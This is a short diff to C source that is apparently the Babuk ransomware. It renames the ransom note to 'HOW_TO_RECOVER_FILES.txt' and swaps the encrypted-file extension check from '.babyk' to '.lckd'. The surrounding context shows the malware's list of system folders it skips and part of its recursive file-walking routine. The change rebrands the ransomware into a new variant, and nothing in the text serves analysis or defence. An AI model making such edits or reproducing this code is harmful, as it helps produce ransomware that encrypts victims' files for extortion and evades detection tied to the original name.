@@ -25,7 +25,7 @@
 #pragma comment(linker, "/ENTRY:entry")
 #pragma comment(linker, "/MERGE:.rdata=.text")
 
-#define NOTE_FILE_NAME L"How To Restore Your Files.txt"
+#define NOTE_FILE_NAME L"HOW_TO_RECOVER_FILES.txt"
 
 static const WCHAR* black[] = { L"Windows", L"Windows.old", L"Tor Browser", L"Internet Explorer", L"Google", L"Opera", L"Opera Software", L"Mozilla", L"Mozilla Firefox", L"$Recycle.Bin", L"ProgramData", L"All Users", L"autorun.inf", L"boot.ini", L"bootfont.bin", L"bootsect.bak", L"bootmgr", L"bootmgr.efi", L"bootmgfw.efi", L"desktop.ini", L"iconcache.db", L"ntldr", L"ntuser.dat", L"ntuser.dat.log", L"ntuser.ini", L"thumbs.db", L"ecdh_pub_k.bin", L"Program Files", L"Program Files (x86)", L"..", L"." };
 
@@ -190,7 +190,7 @@ void find_files_recursive(LPCWSTR dirPath)
                 else {
                     for (int i = lstrlenW(fd.cFileName) - 1; i >= 0; i--) {
                         if (fd.cFileName[i] == L'.') {
-                            if (lstrcmpiW(fd.cFileName + i, L".babyk") == 0) {
+                            if (lstrcmpiW(fd.cFileName + i, L".lckd") == 0) {
                                 _que_push(localDir);
                             }
                             else goto skip;
